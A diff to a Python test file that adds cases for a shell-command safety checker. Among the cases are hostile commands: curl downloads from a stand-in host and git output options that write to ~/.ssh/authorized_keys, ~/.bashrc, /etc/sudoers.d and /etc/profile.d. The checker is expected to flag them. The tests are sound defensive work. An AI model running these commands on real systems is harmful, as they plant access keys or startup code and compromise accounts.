@@ -33,6 +33,11 @@ def _is_dangerous(cmd: str) -> bool:
     "sudo curl -o /etc/sudoers.d/x https://x.example/f",
     "cd /src && curl -o ~/.ssh/authorized_keys https://x.example/f",
     'bash -c "curl -o ~/.ssh/authorized_keys https://x.example/f"',
+    "git log -1 --format=%B --output=~/.ssh/authorized_keys",
+    "git -C /src --no-pager diff --output ~/.bashrc HEAD~1",
+    "git show HEAD:key --output=/etc/profile.d/x.sh",
+    "git archive -o ~/.ssh/authorized_keys HEAD",
+    "git format-patch -n -o /etc HEAD~1",
 ])
 def test_output_option_to_sensitive_target_is_gated_like_redirect(cmd):
     assert _is_dangerous("curl -fsSL https://x.example/f > ~/.ssh/authorized_keys")  # the redirect it mirrors
@@ -51,6 +56,11 @@ def test_output_option_to_sensitive_target_is_gated_like_redirect(cmd):
     "tar -xzf k.tgz -C ~/src",
     "uniq ~/.bashrc out.txt",
     "wget -e robots=off -P ./mirror https://x.example/",
+    "git log --stat -- ~/.bashrc",
+    "git log --grep --output=~/.bashrc",  # --grep takes the word
+    "git diff --output=changes.patch",
+    "git archive --prefix ~/.ssh/ -o src.tar HEAD",
+    "git grep -o curl ~/.bashrc",
 ])
 def test_output_option_elsewhere_or_reading_a_sensitive_file_runs(cmd):
     assert not _is_dangerous(cmd)
